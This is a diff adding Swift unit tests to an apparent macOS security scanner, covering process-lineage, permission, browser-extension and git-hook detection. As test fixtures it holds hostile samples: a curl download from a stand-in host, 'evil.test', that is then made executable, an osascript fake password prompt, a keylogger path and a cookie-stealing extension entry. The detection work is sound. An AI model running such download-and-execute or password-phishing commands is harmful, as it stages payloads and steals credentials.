@@ -1571,4 +1571,147 @@ struct MacShieldTests {
         #expect(pdfHit?.threatName == "Trojan.MacOS.DisguisedMachO")
         #expect(pdfHit?.severity == .critical)
     }
+
+    @Test("v1.7.0 PPID 프로세스 계보(Kill-Chain) 공격 탐지 및 개발자 터미널 오탐 방지")
+    func testPPIDKillChainLineageDetectionV170() {
+        // 1. Google Chrome -> zsh -> osascript password dialog -> .critical!
+        let records: [NativeProcessRecord] = [
+            NativeProcessRecord(pid: 100, ppid: 1, uid: 501, user: "alice", name: "Google Chrome", executablePath: "/Applications/Google Chrome.app/Contents/MacOS/Google Chrome", commandLine: "/Applications/Google Chrome.app/Contents/MacOS/Google Chrome"),
+            NativeProcessRecord(pid: 200, ppid: 100, uid: 501, user: "alice", name: "zsh", executablePath: "/bin/zsh", commandLine: "zsh -c osascript -e 'display dialog \"Password\" with hidden answer'"),
+            NativeProcessRecord(pid: 300, ppid: 200, uid: 501, user: "alice", name: "osascript", executablePath: "/usr/bin/osascript", commandLine: "osascript -e 'display dialog \"System Password\" with hidden answer'"),
+            // Benign developer Terminal -> zsh -> sqlite3 reading project db -> NOT flagged!
+            NativeProcessRecord(pid: 400, ppid: 1, uid: 501, user: "alice", name: "Terminal", executablePath: "/System/Applications/Utilities/Terminal.app/Contents/MacOS/Terminal", commandLine: "Terminal"),
+            NativeProcessRecord(pid: 401, ppid: 400, uid: 501, user: "alice", name: "zsh", executablePath: "/bin/zsh", commandLine: "-zsh"),
+            NativeProcessRecord(pid: 402, ppid: 401, uid: 501, user: "alice", name: "sqlite3", executablePath: "/usr/bin/sqlite3", commandLine: "sqlite3 ~/projects/app.db 'SELECT 1'")
+        ]
+
+        let suspicious = IntrusionAuditService.analyzeNativeProcesses(records)
+        let osaHit = suspicious.first(where: { $0.pid == 300 })
+        #expect(osaHit?.riskLevel == .critical)
+        #expect(osaHit?.riskReasons.first?.contains("Google Chrome → zsh → osascript") == true)
+        #expect(suspicious.contains(where: { $0.pid == 402 }) == false)
+
+        // 2. Microsoft Word -> bash -> curl -o /tmp/stage && chmod +x -> .critical!
+        let wordDrop = IntrusionAuditService.evaluateProcessLineage(
+            name: "bash",
+            commandLine: "bash -c 'curl -fsSL http://evil.test/p -o /tmp/p && chmod +x /tmp/p'",
+            parentChain: ["Microsoft Word"]
+        )
+        #expect(wordDrop?.0 == .critical)
+        #expect(wordDrop?.1.contains("Microsoft Word → bash") == true)
+
+        // 3. Normal Terminal -> zsh -> base64 -d (non-browser origin) -> nil
+        let devBase64 = IntrusionAuditService.evaluateProcessLineage(
+            name: "base64",
+            commandLine: "base64 -d payload.txt",
+            parentChain: ["Terminal", "zsh"]
+        )
+        #expect(devBase64 == nil)
+    }
+
+    @Test("v1.7.0 macOS TCC 민감 권한 감사: 신뢰 앱 통과 vs 임시 경로·원시 인터프리터 탐지")
+    func testTCCPrivacyEntriesEvaluationV170() {
+        let entries: [(service: String, client: String)] = [
+            ("kTCCServiceSystemPolicyAllFiles", "com.apple.Terminal"),
+            ("kTCCServiceAccessibility", "com.raycast.macos"),
+            ("kTCCServiceScreenCapture", "com.obsproject.obs-studio"),
+            ("kTCCServiceListenEvent", "/tmp/stealth_keylogger"),
+            ("kTCCServiceAccessibility", "/usr/bin/osascript")
+        ]
+        let hits = IntrusionAuditService.evaluateTCCEntries(entries)
+        #expect(hits.count == 2)
+        #expect(hits.contains(where: { $0.contains("/tmp/stealth_keylogger") }))
+        #expect(hits.contains(where: { $0.contains("/usr/bin/osascript") }))
+    }
+
+    @Test("v1.7.0 Safari·Firefox 확장 감사 및 Git 전역 hooksPath 파싱")
+    func testSafariFirefoxExtensionsAndGitGlobalHooksV170() throws {
+        // 1. Firefox extensions.json: unsigned + <all_urls> -> .high, built-in/safe -> ignored
+        let ffJSON = """
+        {
+          "addons": [
+            {
+              "id": "evil@stealer.test",
+              "active": true,
+              "location": "app-profile",
+              "signedState": 0,
+              "defaultLocale": {"name": "Shady Helper"},
+              "userPermissions": {"permissions": ["cookies"], "origins": ["<all_urls>"]}
+            },
+            {
+              "id": "safe@addon.test",
+              "active": true,
+              "location": "app-profile",
+              "signedState": 2,
+              "defaultLocale": {"name": "Clean Reader"},
+              "userPermissions": {"permissions": ["storage"], "origins": []}
+            },
+            {
+              "id": "builtin@mozilla.org",
+              "active": true,
+              "location": "app-builtin",
+              "signedState": 2,
+              "userPermissions": {"permissions": ["cookies"], "origins": ["<all_urls>"]}
+            }
+          ]
+        }
+        """.data(using: .utf8)!
+        let ffHits = IntrusionAuditService.evaluateFirefoxExtensionsJSON(data: ffJSON, profilePath: "/tmp/extensions.json")
+        #expect(ffHits.count == 1)
+        #expect(ffHits.first?.riskLevel == .high)
+        #expect(ffHits.first?.label == "Firefox: Shady Helper")
+
+        // 2. Safari Extensions.plist: signed with Apple Team ID -> clean; missing Team ID -> .medium
+        let safariDict: [String: Any] = [
+            "com.1password.safari (2BUA8C4S2C)": ["Enabled": true, "Bundle Directory Name": "1Password.appex"],
+            "com.unknown.hijacker": ["Enabled": true, "Bundle Directory Name": "Hijack.appex"]
+        ]
+        let safariData = try PropertyListSerialization.data(fromPropertyList: safariDict, format: .xml, options: 0)
+        let safariHits = IntrusionAuditService.evaluateSafariExtensionsPlist(data: safariData, plistPath: "/tmp/Extensions.plist")
+        #expect(safariHits.count == 1)
+        #expect(safariHits.first?.riskLevel == .medium)
+
+        // 3. ~/.gitconfig core.hooksPath parsing
+        let gitConfig = """
+        [user]
+            name = Alice
+        [core]
+            editor = vim
+            hooksPath = "/tmp/evil-hooks" # inline comment
+        """
+        #expect(IntrusionAuditService.parseGitGlobalHooksPath(from: gitConfig) == "/tmp/evil-hooks")
+        #expect(IntrusionAuditService.parseGitGlobalHooksPath(from: "[user]\n\tname = Bob\n") == nil)
+    }
+
+    @Test("v1.7.0 역방향 DNS(PTR) 정규화·캐시 및 예약 스캔·설정 하위 호환성")
+    func testReverseDNSAndScheduledScanV170() throws {
+        // 1. Reverse DNS hostname sanitization & private IP skip
+        #expect(ReverseDNSService.cleanHostname("DNS.Google. ") == "dns.google")
+        #expect(ReverseDNSService.cleanHostname("ec2-1-2-3-4.compute-1.amazonaws.com.") == "ec2-1-2-3-4.compute-1.amazonaws.com")
+        #expect(ReverseDNSService.shared.cachedHostnameOrSchedule(for: "127.0.0.1") == "")
+        #expect(ReverseDNSService.shared.cachedHostnameOrSchedule(for: "192.168.1.10") == "")
+
+        // 2. Scheduled scan due logic
+        var cal = Calendar(identifier: .gregorian)
+        cal.timeZone = TimeZone(secondsFromGMT: 0)!
+        let now11AM = cal.date(from: DateComponents(year: 2026, month: 12, day: 19, hour: 11, minute: 0))!
+        let now8AM = cal.date(from: DateComponents(year: 2026, month: 12, day: 19, hour: 8, minute: 0))!
+        let earlierToday = cal.date(from: DateComponents(year: 2026, month: 12, day: 19, hour: 10, minute: 5))!
+        let yesterday = cal.date(from: DateComponents(year: 2026, month: 12, day: 18, hour: 10, minute: 5))!
+
+        #expect(SecurityCoordinator.isScheduledScanDue(cadence: .off, scheduledHour: 10, lastRun: nil, now: now11AM, calendar: cal) == false)
+        #expect(SecurityCoordinator.isScheduledScanDue(cadence: .daily, scheduledHour: 10, lastRun: nil, now: now8AM, calendar: cal) == false)
+        #expect(SecurityCoordinator.isScheduledScanDue(cadence: .daily, scheduledHour: 10, lastRun: nil, now: now11AM, calendar: cal) == true)
+        #expect(SecurityCoordinator.isScheduledScanDue(cadence: .daily, scheduledHour: 10, lastRun: earlierToday, now: now11AM, calendar: cal) == false)
+        #expect(SecurityCoordinator.isScheduledScanDue(cadence: .daily, scheduledHour: 10, lastRun: yesterday, now: now11AM, calendar: cal) == true)
+        #expect(SecurityCoordinator.isScheduledScanDue(cadence: .weekly, scheduledHour: 10, lastRun: yesterday, now: now11AM, calendar: cal) == false)
+
+        // 3. Backward-compatible decoding of legacy ShieldSettings JSON (without v1.7.0 fields)
+        let legacyJSON = """
+        {"responseMode":"ask_before_action","realtimeProtectionEnabled":true,"networkPollIntervalSeconds":8,"monitorDownloadsEnabled":true,"monitorPersistenceEnabled":true,"monitorNetworkEnabled":true,"monitorVolumesEnabled":true,"clipboardGuardEnabled":true,"autoSyncThreatIntel":true,"autoCheckUpdates":true,"notificationsEnabled":true,"trustedProcessNames":[],"trustedIPs":[],"trustedPersistenceLabels":[],"excludedScanPaths":[]}
+        """.data(using: .utf8)!
+        let decoded = try JSONDecoder().decode(ShieldSettings.self, from: legacyJSON)
+        #expect(decoded.scheduledScanCadence == .daily)
+        #expect(decoded.scheduledScanHour == 10)
+    }
 }
